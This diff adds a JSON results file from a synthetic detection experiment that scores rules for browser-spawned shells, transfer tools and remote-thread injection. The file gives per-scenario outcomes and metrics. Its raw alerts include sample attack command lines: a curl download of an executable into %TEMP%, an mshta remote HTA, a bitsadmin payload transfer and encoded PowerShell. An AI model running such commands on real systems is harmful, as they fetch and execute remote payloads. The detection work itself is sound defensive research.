@@ -1,0 +1,494 @@
+{
+  "schema": "bluemoon-detection-experiment-v2",
+  "dataset": "fixtures/extended-detection-scenarios.ndjson",
+  "synthetic_only": true,
+  "positive_class_definition": "Synthetic post-exploitation scenarios modeling BlueMoon-like browser-descendant shells, script hosts, transfer tools with network indicators, or unauthorized CreateRemoteThread into Chromium browsers.",
+  "negative_class_definition": "Synthetic benign browser operations, non-browser admin utilities, benign curl --version, updaters, canonical System32 csrss.exe threads, and noisy benign helpers/accessibility hooks.",
+  "methodology_audit_notes": [
+    "Confusion matrix is computed strictly at the scenario_id level (N=20 scenarios across 24 NDJSON rows; CTX-EXPLORER and P3 context rows verified to trigger 0 alerts).",
+    "Scenarios P8 (missing intermediate parent ProcessGuid) and P9 (empty CommandLine on browser-spawned curl.exe) lack mandatory observable fields surfaced by find_telemetry_gaps and are classified UNOBSERVABLE rather than silent negatives.",
+    "Scenario independence caveat: P4 (curl.exe) is a step inside P3s {SCEN-P3-BMCMD} cmd.exe chain, and several scenarios reuse N1s browser session context ({SCEN-N1-BROK}/{SCEN-N1-REND}).",
+    "Original strict end-to-end N=20 results (where P8 and P9 counted as FN) are preserved under metrics_strict_end_to_end_baseline for historical comparison."
+  ],
+  "metrics_audited_observable": {
+    "total_scenarios": 20,
+    "unobservable_scenarios": 2,
+    "observable_scenarios": 18,
+    "observable_positives": 8,
+    "observable_negatives": 10,
+    "positive_telemetry_observability_rate": 0.8,
+    "true_positives": 7,
+    "false_positives": 2,
+    "false_negatives": 1,
+    "true_negatives": 8,
+    "precision": 0.7778,
+    "recall": 0.875,
+    "f1_score": 0.8235
+  },
+  "metrics_strict_end_to_end_baseline": {
+    "total_scenarios": 20,
+    "positives": 10,
+    "negatives": 10,
+    "true_positives": 7,
+    "false_positives": 2,
+    "false_negatives": 3,
+    "true_negatives": 8,
+    "precision": 0.7778,
+    "recall": 0.7,
+    "f1_score": 0.7368
+  },
+  "scenarios": [
+    {
+      "scenario_id": "N1",
+      "ground_truth": "negative",
+      "predicted": "negative",
+      "outcome": "TN",
+      "legacy_strict_end_to_end_outcome": "TN",
+      "telemetry_gap_type": null,
+      "severity": "none",
+      "rule": null,
+      "reasons": []
+    },
+    {
+      "scenario_id": "N2",
+      "ground_truth": "negative",
+      "predicted": "negative",
+      "outcome": "TN",
+      "legacy_strict_end_to_end_outcome": "TN",
+      "telemetry_gap_type": null,
+      "severity": "none",
+      "rule": null,
+      "reasons": []
+    },
+    {
+      "scenario_id": "N3",
+      "ground_truth": "negative",
+      "predicted": "negative",
+      "outcome": "TN",
+      "legacy_strict_end_to_end_outcome": "TN",
+      "telemetry_gap_type": null,
+      "severity": "none",
+      "rule": null,
+      "reasons": []
+    },
+    {
+      "scenario_id": "N4",
+      "ground_truth": "negative",
+      "predicted": "negative",
+      "outcome": "TN",
+      "legacy_strict_end_to_end_outcome": "TN",
+      "telemetry_gap_type": null,
+      "severity": "none",
+      "rule": null,
+      "reasons": []
+    },
+    {
+      "scenario_id": "N5",
+      "ground_truth": "negative",
+      "predicted": "negative",
+      "outcome": "TN",
+      "legacy_strict_end_to_end_outcome": "TN",
+      "telemetry_gap_type": null,
+      "severity": "none",
+      "rule": null,
+      "reasons": []
+    },
+    {
+      "scenario_id": "N6",
+      "ground_truth": "negative",
+      "predicted": "negative",
+      "outcome": "TN",
+      "legacy_strict_end_to_end_outcome": "TN",
+      "telemetry_gap_type": null,
+      "severity": "none",
+      "rule": null,
+      "reasons": []
+    },
+    {
+      "scenario_id": "N7",
+      "ground_truth": "negative",
+      "predicted": "negative",
+      "outcome": "TN",
+      "legacy_strict_end_to_end_outcome": "TN",
+      "telemetry_gap_type": null,
+      "severity": "none",
+      "rule": null,
+      "reasons": []
+    },
+    {
+      "scenario_id": "N8",
+      "ground_truth": "negative",
+      "predicted": "negative",
+      "outcome": "TN",
+      "legacy_strict_end_to_end_outcome": "TN",
+      "telemetry_gap_type": null,
+      "severity": "none",
+      "rule": null,
+      "reasons": []
+    },
+    {
+      "scenario_id": "N9",
+      "ground_truth": "negative",
+      "predicted": "positive",
+      "outcome": "FP",
+      "legacy_strict_end_to_end_outcome": "FP",
+      "telemetry_gap_type": null,
+      "severity": "medium",
+      "rule": "BLUEMOON-LIKE-BROWSER-DESCENDANT-EXECUTION",
+      "reasons": [
+        "browser_ancestor_in_process_guid_lineage",
+        "browser_descendant_started_command_or_transfer_utility"
+      ]
+    },
+    {
+      "scenario_id": "N10",
+      "ground_truth": "negative",
+      "predicted": "positive",
+      "outcome": "FP",
+      "legacy_strict_end_to_end_outcome": "FP",
+      "telemetry_gap_type": null,
+      "severity": "high",
+      "rule": "BLUEMOON-LIKE-BROWSER-REMOTE-THREAD",
+      "reasons": [
+        "cross_process_remote_thread_into_browser",
+        "non_browser_process_injected_browser"
+      ]
+    },
+    {
+      "scenario_id": "P1",
+      "ground_truth": "positive",
+      "predicted": "positive",
+      "outcome": "TP",
+      "legacy_strict_end_to_end_outcome": "TP",
+      "telemetry_gap_type": null,
+      "severity": "medium",
+      "rule": "BLUEMOON-LIKE-BROWSER-DESCENDANT-EXECUTION",
+      "reasons": [
+        "browser_ancestor_in_process_guid_lineage",
+        "browser_descendant_started_command_or_transfer_utility"
+      ]
+    },
+    {
+      "scenario_id": "P2",
+      "ground_truth": "positive",
+      "predicted": "positive",
+      "outcome": "TP",
+      "legacy_strict_end_to_end_outcome": "TP",
+      "telemetry_gap_type": null,
+      "severity": "high",
+      "rule": "BLUEMOON-LIKE-BROWSER-DESCENDANT-EXECUTION",
+      "reasons": [
+        "browser_ancestor_in_process_guid_lineage",
+        "browser_descendant_started_command_or_transfer_utility",
+        "encoded_or_hidden_execution_indicator"
+      ]
+    },
+    {
+      "scenario_id": "P3",
+      "ground_truth": "positive",
+      "predicted": "positive",
+      "outcome": "TP",
+      "legacy_strict_end_to_end_outcome": "TP",
+      "telemetry_gap_type": null,
+      "severity": "high",
+      "rule": "BLUEMOON-LIKE-BROWSER-DESCENDANT-EXECUTION",
+      "reasons": [
+        "browser_ancestor_in_process_guid_lineage",
+        "browser_descendant_started_command_or_transfer_utility",
+        "network_or_download_indicator"
+      ]
+    },
+    {
+      "scenario_id": "P4",
+      "ground_truth": "positive",
+      "predicted": "positive",
+      "outcome": "TP",
+      "legacy_strict_end_to_end_outcome": "TP",
+      "telemetry_gap_type": null,
+      "severity": "high",
+      "rule": "BLUEMOON-LIKE-BROWSER-DESCENDANT-EXECUTION",
+      "reasons": [
+        "browser_ancestor_in_process_guid_lineage",
+        "browser_descendant_started_command_or_transfer_utility",
+        "network_or_download_indicator"
+      ]
+    },
+    {
+      "scenario_id": "P5",
+      "ground_truth": "positive",
+      "predicted": "positive",
+      "outcome": "TP",
+      "legacy_strict_end_to_end_outcome": "TP",
+      "telemetry_gap_type": null,
+      "severity": "high",
+      "rule": "BLUEMOON-LIKE-BROWSER-DESCENDANT-EXECUTION",
+      "reasons": [
+        "browser_ancestor_in_process_guid_lineage",
+        "browser_descendant_started_command_or_transfer_utility",
+        "network_or_download_indicator"
+      ]
+    },
+    {
+      "scenario_id": "P6",
+      "ground_truth": "positive",
+      "predicted": "positive",
+      "outcome": "TP",
+      "legacy_strict_end_to_end_outcome": "TP",
+      "telemetry_gap_type": null,
+      "severity": "high",
+      "rule": "BLUEMOON-LIKE-BROWSER-REMOTE-THREAD",
+      "reasons": [
+        "cross_process_remote_thread_into_browser",
+        "renderer_process_injected_browser_process"
+      ]
+    },
+    {
+      "scenario_id": "P7",
+      "ground_truth": "positive",
+      "predicted": "positive",
+      "outcome": "TP",
+      "legacy_strict_end_to_end_outcome": "TP",
+      "telemetry_gap_type": null,
+      "severity": "high",
+      "rule": "BLUEMOON-LIKE-BROWSER-DESCENDANT-EXECUTION",
+      "reasons": [
+        "browser_ancestor_in_process_guid_lineage",
+        "browser_descendant_started_command_or_transfer_utility",
+        "network_or_download_indicator"
+      ]
+    },
+    {
+      "scenario_id": "P8",
+      "ground_truth": "positive",
+      "predicted": "unobservable",
+      "outcome": "UNOBSERVABLE",
+      "legacy_strict_end_to_end_outcome": "FN",
+      "telemetry_gap_type": "missing_parent_process_guid_record",
+      "severity": "none",
+      "rule": null,
+      "reasons": []
+    },
+    {
+      "scenario_id": "P9",
+      "ground_truth": "positive",
+      "predicted": "unobservable",
+      "outcome": "UNOBSERVABLE",
+      "legacy_strict_end_to_end_outcome": "FN",
+      "telemetry_gap_type": "missing_command_line_for_transfer_tool",
+      "severity": "none",
+      "rule": null,
+      "reasons": []
+    },
+    {
+      "scenario_id": "P10",
+      "ground_truth": "positive",
+      "predicted": "negative",
+      "outcome": "FN",
+      "legacy_strict_end_to_end_outcome": "FN",
+      "telemetry_gap_type": null,
+      "severity": "none",
+      "rule": null,
+      "reasons": []
+    }
+  ],
+  "alerts_raw": [
+    {
+      "rule": "BLUEMOON-LIKE-BROWSER-DESCENDANT-EXECUTION",
+      "severity": "medium",
+      "classification": "heuristic_requires_analyst_review",
+      "cve_exploitation_proven": false,
+      "timestamp_utc": "2026-09-01T10:07:00Z",
+      "image": "C:\\Windows\\System32\\cmd.exe",
+      "parent_image": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",
+      "command_line": "cmd.exe /c \"C:\\Program Files\\ExampleCorp\\SSOHelper\\sso.cmd\"",
+      "process_guid": "{SCEN-N9-EXTCMD}",
+      "parent_process_guid": "{SCEN-N1-BROK}",
+      "lineage_toward_browser": [
+        "chrome.exe"
+      ],
+      "reasons": [
+        "browser_ancestor_in_process_guid_lineage",
+        "browser_descendant_started_command_or_transfer_utility"
+      ]
+    },
+    {
+      "rule": "BLUEMOON-LIKE-BROWSER-REMOTE-THREAD",
+      "severity": "high",
+      "classification": "heuristic_requires_analyst_review",
+      "cve_exploitation_proven": false,
+      "timestamp_utc": "2026-09-01T10:08:00Z",
+      "source_image": "C:\\Program Files\\ExampleA11y\\screenreader.exe",
+      "target_image": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",
+      "source_process_guid": "{A11Y-CTX-01}",
+      "target_process_guid": "{SCEN-N1-BROK}",
+      "start_module": "C:\\Program Files\\ExampleA11y\\hook.dll",
+      "start_function": "InitA11yHook",
+      "reasons": [
+        "cross_process_remote_thread_into_browser",
+        "non_browser_process_injected_browser"
+      ]
+    },
+    {
+      "rule": "BLUEMOON-LIKE-BROWSER-DESCENDANT-EXECUTION",
+      "severity": "medium",
+      "classification": "heuristic_requires_analyst_review",
+      "cve_exploitation_proven": false,
+      "timestamp_utc": "2026-09-01T11:00:05Z",
+      "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "parent_image": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",
+      "command_line": "powershell.exe -NoProfile -Command Get-Date",
+      "process_guid": "{SCEN-P1-SHELL}",
+      "parent_process_guid": "{SCEN-N1-REND}",
+      "lineage_toward_browser": [
+        "chrome.exe"
+      ],
+      "reasons": [
+        "browser_ancestor_in_process_guid_lineage",
+        "browser_descendant_started_command_or_transfer_utility"
+      ]
+    },
+    {
+      "rule": "BLUEMOON-LIKE-BROWSER-DESCENDANT-EXECUTION",
+      "severity": "high",
+      "classification": "heuristic_requires_analyst_review",
+      "cve_exploitation_proven": false,
+      "timestamp_utc": "2026-09-01T11:01:05Z",
+      "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "parent_image": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",
+      "command_line": "powershell.exe -EncodedCommand UwB0AGEAcgB0AA==",
+      "process_guid": "{SCEN-P2-ENC}",
+      "parent_process_guid": "{SCEN-N1-REND}",
+      "lineage_toward_browser": [
+        "chrome.exe"
+      ],
+      "reasons": [
+        "browser_ancestor_in_process_guid_lineage",
+        "browser_descendant_started_command_or_transfer_utility",
+        "encoded_or_hidden_execution_indicator"
+      ]
+    },
+    {
+      "rule": "BLUEMOON-LIKE-BROWSER-DESCENDANT-EXECUTION",
+      "severity": "high",
+      "classification": "heuristic_requires_analyst_review",
+      "cve_exploitation_proven": false,
+      "timestamp_utc": "2026-09-01T11:02:05Z",
+      "image": "C:\\Windows\\System32\\cmd.exe",
+      "parent_image": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",
+      "command_line": "cmd.exe /c curl -f -sS -o \"%TEMP%\\msgbox.exe\" \"https://example.invalid/msgbox.exe\"",
+      "process_guid": "{SCEN-P3-BMCMD}",
+      "parent_process_guid": "{SCEN-P3-BROK}",
+      "lineage_toward_browser": [
+        "chrome.exe"
+      ],
+      "reasons": [
+        "browser_ancestor_in_process_guid_lineage",
+        "browser_descendant_started_command_or_transfer_utility",
+        "network_or_download_indicator"
+      ]
+    },
+    {
+      "rule": "BLUEMOON-LIKE-BROWSER-DESCENDANT-EXECUTION",
+      "severity": "high",
+      "classification": "heuristic_requires_analyst_review",
+      "cve_exploitation_proven": false,
+      "timestamp_utc": "2026-09-01T11:02:07Z",
+      "image": "C:\\Windows\\System32\\curl.exe",
+      "parent_image": "C:\\Windows\\System32\\cmd.exe",
+      "command_line": "curl.exe -f -sS -o \"%TEMP%\\msgbox.exe\" \"https://example.invalid/msgbox.exe\"",
+      "process_guid": "{SCEN-P4-CURL}",
+      "parent_process_guid": "{SCEN-P3-BMCMD}",
+      "lineage_toward_browser": [
+        "cmd.exe",
+        "chrome.exe"
+      ],
+      "reasons": [
+        "browser_ancestor_in_process_guid_lineage",
+        "browser_descendant_started_command_or_transfer_utility",
+        "network_or_download_indicator"
+      ]
+    },
+    {
+      "rule": "BLUEMOON-LIKE-BROWSER-DESCENDANT-EXECUTION",
+      "severity": "high",
+      "classification": "heuristic_requires_analyst_review",
+      "cve_exploitation_proven": false,
+      "timestamp_utc": "2026-09-01T11:03:05Z",
+      "image": "C:\\Windows\\System32\\mshta.exe",
+      "parent_image": "C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe",
+      "command_line": "mshta.exe https://example.invalid/stage.hta",
+      "process_guid": "{SCEN-P5-MSHTA}",
+      "parent_process_guid": "{SCEN-EDGE-01}",
+      "lineage_toward_browser": [
+        "msedge.exe"
+      ],
+      "reasons": [
+        "browser_ancestor_in_process_guid_lineage",
+        "browser_descendant_started_command_or_transfer_utility",
+        "network_or_download_indicator"
+      ]
+    },
+    {
+      "rule": "BLUEMOON-LIKE-BROWSER-REMOTE-THREAD",
+      "severity": "high",
+      "classification": "heuristic_requires_analyst_review",
+      "cve_exploitation_proven": false,
+      "timestamp_utc": "2026-09-01T11:04:05Z",
+      "source_image": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",
+      "target_image": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",
+      "source_process_guid": "{SCEN-N1-REND}",
+      "target_process_guid": "{SCEN-N1-BROK}",
+      "start_module": "",
+      "start_function": "",
+      "reasons": [
+        "cross_process_remote_thread_into_browser",
+        "renderer_process_injected_browser_process"
+      ]
+    },
+    {
+      "rule": "BLUEMOON-LIKE-BROWSER-DESCENDANT-EXECUTION",
+      "severity": "high",
+      "classification": "heuristic_requires_analyst_review",
+      "cve_exploitation_proven": false,
+      "timestamp_utc": "2026-09-01T11:05:05Z",
+      "image": "C:\\Windows\\System32\\bitsadmin.exe",
+      "parent_image": "C:\\Program Files\\BraveSoftware\\Brave-Browser\\Application\\brave.exe",
+      "command_line": "bitsadmin.exe /transfer job1 https://example.invalid/drop.bin C:\\Users\\Public\\drop.bin",
+      "process_guid": "{SCEN-P7-BITS}",
+      "parent_process_guid": "{SCEN-BRAVE-01}",
+      "lineage_toward_browser": [
+        "brave.exe"
+      ],
+      "reasons": [
+        "browser_ancestor_in_process_guid_lineage",
+        "browser_descendant_started_command_or_transfer_utility",
+        "network_or_download_indicator"
+      ]
+    }
+  ],
+  "telemetry_gaps_raw": [
+    {
+      "gap_type": "missing_source_process_event_for_system_injector",
+      "event_id": "8",
+      "source_image": "C:\\Windows\\System32\\csrss.exe",
+      "target_image": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",
+      "source_process_guid": "{CSRSS-CTX-01}",
+      "target_process_guid": "{SCEN-N1-BROK}"
+    },
+    {
+      "gap_type": "missing_parent_process_guid_record",
+      "event_id": "1",
+      "image": "C:\\Windows\\System32\\curl.exe",
+      "parent_image": "C:\\Windows\\System32\\cmd.exe",
+      "process_guid": "{SCEN-P8-DROPPED}",
+      "parent_process_guid": "{MISSING-CMD-GUID}"
+    },
+    {
+      "gap_type": "missing_command_line_for_transfer_tool",
+      "event_id": "1",
+      "image": "C:\\Windows\\System32\\curl.exe",
+      "parent_image": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",
+      "process_guid": "{SCEN-P9-NOCMD}"
+    }
+  ]
+}
